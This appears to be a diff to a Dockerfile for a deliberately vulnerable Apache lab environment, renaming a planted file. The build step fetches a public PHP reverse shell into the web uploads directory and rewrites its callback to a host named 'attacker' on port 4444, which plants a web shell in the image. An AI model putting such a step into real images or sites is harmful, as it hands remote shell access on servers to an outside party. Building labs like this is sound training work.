@@ -36,9 +36,9 @@ COPY apache-lab.conf /etc/apache2/conf-enabled/lab.conf
 COPY lab-entrypoint.sh /usr/local/bin/lab-entrypoint.sh
 RUN chmod +x /usr/local/bin/lab-entrypoint.sh \
     && mkdir -p /var/www/html/backoffice/uploads
-RUN curl -fSsL -o /var/www/html/backoffice/uploads/Mangaichi.php https://github.com/pentestmonkey/php-reverse-shell/raw/master/php-reverse-shell.php \
-    && sed -i -e 's/127.0.0.1/attacker/' /var/www/html/backoffice/uploads/Mangaichi.php \
-    && sed -i -e 's/port = 1234/port = 4444/' /var/www/html/backoffice/uploads/Mangaichi.php
+RUN curl -fSsL -o /var/www/html/backoffice/uploads/shell.php https://github.com/pentestmonkey/php-reverse-shell/raw/master/php-reverse-shell.php \
+    && sed -i -e 's/127.0.0.1/attacker/' /var/www/html/backoffice/uploads/shell.php \
+    && sed -i -e 's/port = 1234/port = 4444/' /var/www/html/backoffice/uploads/shell.php
 RUN chown -R www-data:www-data /var/www/html/backoffice/uploads
 
 EXPOSE 80 22
